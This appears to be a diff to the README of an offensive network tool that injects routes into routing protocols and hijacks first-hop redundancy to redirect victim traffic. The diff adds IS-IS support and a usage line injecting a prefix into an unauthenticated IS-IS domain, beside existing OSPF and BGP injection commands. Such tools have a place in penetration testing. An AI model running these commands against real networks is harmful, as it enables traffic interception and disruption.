@@ -9,7 +9,7 @@ routes or hijack the first hop and redirect victim traffic through the attacker.
 
 | Class | Protocols |
 |-------|-----------|
-| DRP   | OSPFv2, EIGRP, RIP, BGP |
+| DRP   | OSPFv2, EIGRP, RIP, BGP, IS-IS |
 | FHRP  | HSRP (v1 & v2), VRRP |
 
 BGP targets are fingerprinted from their OPEN message; a session carried
@@ -98,6 +98,9 @@ sudo .venv/bin/python main.py --interface eth0 --protocol ospf --inject 10.0.0.0
 
 # Inject a prefix into an unauthenticated BGP peer
 sudo .venv/bin/python main.py --interface eth0 --protocol bgp --inject 203.0.113.0/24 --target <victim-ip>
+
+# Inject into an unauthenticated IS-IS domain
+sudo .venv/bin/python main.py --interface eth0 --protocol isis --inject 10.44.44.0/24 --target <victim-ip>
 
 # Clean up afterwards
 sudo .venv/bin/python main.py --interface eth0 --clean
